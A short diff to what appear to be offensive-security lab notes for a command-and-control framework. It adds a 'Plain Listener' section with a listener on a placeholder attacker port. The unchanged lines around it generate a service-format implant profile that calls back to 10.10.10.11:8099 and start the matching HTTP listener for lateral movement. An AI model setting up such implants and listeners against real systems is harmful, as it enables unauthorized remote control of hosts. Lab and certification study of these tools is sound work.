@@ -16,3 +16,7 @@
 
     profiles new --http 10.10.10.11:8099 --format service osep-lateral
     http -L 10.10.10.11 --lport 8099
+
+### 4) Plain Listener
+
+    http --lport ATTACKER_PORT
